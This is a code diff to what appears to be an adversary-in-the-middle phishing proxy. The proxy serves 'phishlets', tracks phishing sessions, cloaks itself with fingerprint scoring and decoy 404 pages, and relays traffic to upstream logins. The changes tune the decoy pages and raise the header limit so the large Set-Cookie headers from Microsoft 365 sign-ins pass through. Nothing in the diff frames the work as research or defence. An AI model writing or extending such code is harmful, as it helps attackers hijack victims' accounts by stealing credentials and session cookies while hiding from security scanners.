@@ -391,7 +391,7 @@ class ProxyServer {
     const phishlet = this.phishletForHost(host);
     if (!phishlet) {
       record.status = 404;
-      return this.sendDecoy(res, 404, 'Not Found');
+      return this.sendDecoy(res, 404, 'Page not found');
     }
 
     // Session identity: a cookie the browser carries across every phish
@@ -490,7 +490,7 @@ class ProxyServer {
     if (verdict.decision === 'decoy') {
       record.status = 404;
       record.note = `decoy(${verdict.gate || '?'}): ${verdict.reason || ''}`;
-      return this.sendDecoy(res, 404, 'Not Found');
+      return this.sendDecoy(res, 404, 'Page not found');
     }
     if (verdict.delayMs) {
       // Delay is applied after the cheap gates so it only costs real visitors.
@@ -668,7 +668,7 @@ class ProxyServer {
     const route = resolveUpstream(phishlet, host, url);
     if (!route) {
       record.status = 404;
-      return this.sendDecoy(res, 404, 'Not Found');
+      return this.sendDecoy(res, 404, 'Page not found');
     }
 
     const override = this.hostOverrides.get(host);
@@ -701,7 +701,7 @@ class ProxyServer {
       const result = this.cloak.acceptFingerprint(config, { sessionId, body, baseDomain: phishlet.baseDomain });
       if (!result.ok) {
         record.status = 404;
-        return this.sendDecoy(res, 404, 'Not Found');
+        return this.sendDecoy(res, 404, 'Page not found');
       }
       record.status = 204;
       record.note = `fingerprint score ${result.score}`;
@@ -743,7 +743,7 @@ class ProxyServer {
   }
 
   sendDecoy(res, status, title, host) {
-    const body = this.cloak.decoy(host || '');
+    const body = this.cloak.decoy(host || '', title);
     res.writeHead(status, {
       'content-type': 'text/html; charset=utf-8',
       'content-length': Buffer.byteLength(body),
@@ -963,7 +963,11 @@ class ProxyServer {
         headers: upstreamHeaders,
         timeout: this.timeout,
         rejectUnauthorized: true,
-        minVersion: 'TLSv1.2'
+        minVersion: 'TLSv1.2',
+        // Upstream answers can also exceed Node's 16 KB header cap (M365 stacks
+        // many large Set-Cookie headers on the final form_post), which surfaces
+        // as `Parse Error: Header overflow` on the outbound side.
+        maxHeaderSize: 65536
       };
 
       let upstream;
